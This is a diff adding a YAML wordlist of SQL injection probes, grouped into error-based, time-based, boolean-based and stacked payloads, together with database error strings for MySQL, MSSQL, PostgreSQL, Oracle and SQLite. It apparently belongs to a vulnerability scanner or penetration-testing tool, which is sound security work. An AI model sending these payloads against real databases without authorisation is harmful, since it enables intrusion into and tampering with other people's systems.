@@ -1,0 +1,46 @@
+error_based:
+  - "'"
+  - '"'
+  - "')"
+  - "'))"
+  - "';"
+  - "' OR '1'='1"
+  - "' OR 1=1--"
+  - '" OR "1"="1'
+  - "' AND 1=CAST('x' AS INT)--"
+  - "' UNION SELECT NULL--"
+  - "' UNION SELECT NULL,NULL--"
+  - "' UNION SELECT NULL,NULL,NULL--"
+time_based:
+  - "' AND SLEEP(5)--"
+  - "'; WAITFOR DELAY '0:0:5'--"
+  - "' AND pg_sleep(5)--"
+  - "' OR SLEEP(5)#"
+boolean_based:
+  - "' AND '1'='1"
+  - "' AND '1'='2"
+  - "' OR '1'='1"
+  - "' OR '1'='2"
+stacked:
+  - "'; SELECT SLEEP(5)--"
+errors:
+  mysql:
+    - "You have an error in your SQL syntax"
+    - "mysql_fetch"
+    - "Warning: mysql"
+    - "MySQLSyntaxErrorException"
+  mssql:
+    - "Microsoft OLE DB Provider for SQL Server"
+    - "Unclosed quotation mark"
+    - "SqlException"
+  postgres:
+    - "PostgreSQL query failed"
+    - "PSQLException"
+    - "unterminated quoted string"
+  oracle:
+    - "ORA-01756"
+    - "ORA-00933"
+  sqlite:
+    - "SQLite/JDBCDriver"
+    - "sqlite3.OperationalError"
+    - "unrecognized token"
